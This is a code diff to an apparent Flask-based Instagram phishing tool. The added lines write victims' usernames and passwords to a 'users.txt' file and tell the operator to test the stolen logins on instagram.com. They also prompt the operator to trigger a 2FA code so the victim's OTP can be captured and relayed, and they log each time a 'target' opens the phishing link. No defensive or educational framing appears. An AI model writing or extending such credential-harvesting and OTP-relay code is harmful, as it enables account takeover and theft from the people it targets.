@@ -28,22 +28,21 @@ def style():
         "╚══════════════════════════════════════╝"
     ]
 
-    colors = [
-        "bright_blue",
-        "bright_blue",
-        "bright_cyan",
-        "bright_red",
-        "bright_magenta",
-        "bright_blue",
-        "bright_blue"
-    ]
+    for i, line in enumerate(lines):
 
-    for line, color in zip(lines, colors):
-        for char in line:
-            console.print(char, style=color, end="")
-            time.sleep(0.02)
+        if i in (0, 1, 5, 6):
+            for char in line:
+                console.print(char, style="bright_white", end="")
+                time.sleep(0.02)
+
+        else:
+            label, answer = line.split(":", 1)
+
+            console.print(label, style="bold yellow", end="")
+            console.print(":", style="bold red", end="")
+            console.print(answer, style="bold green", end="")
+
         console.print()
-
     time.sleep(2)
 
     disclaimer = [
@@ -95,6 +94,10 @@ def home():
         print("[bold red]================================\n", end="")
         # global choice
         # choice = input("Continue? (yes/no): ").lower().strip()
+        with open("users.txt", "a") as file:
+            file.write(f"\nUsername : {username}, Password : {password}")
+            print("[bold white][+] Saved to 'users.txt' file")
+        print("[bold red][!] [bold green]Go to 'instagram.com' and check whether the details are correct or not")
 
         return render_template("processing.html")
 
@@ -119,6 +122,7 @@ def process():
     if choice == "0":
         return render_template("success.html")
     if choice == "1":
+        print("[bold red][!] [bold green]Go to 'instagram.com' and send the 2FA code to the target or OTP to login")
         return render_template("ask_otp.html")
     if choice == "2":
         return render_template("failed.html")
@@ -131,6 +135,8 @@ def verify():
     print("[bold red]======= OTP RECEIVED ======")
     print("[bold cyan][+] [bold green]Received OTP:", otp)
     print("[bold red]===========================")
+
+    print("[bold red][!] [bold green]Go to 'instagram.com' and check whether the OTP is correct or not")
 
     print("""
 [bold magenta][0] [bold yellow]User entered correct OTP!
@@ -146,6 +152,10 @@ def verify():
         return render_template("failed.html")
     
     return render_template("ask_otp.html")
+
+@app.before_request
+def user_connected():
+    print(f"[bold red][+] [bold white]Target interacted with the link!")
 
 if __name__ == "__main__":
     subprocess.run(["clear"])
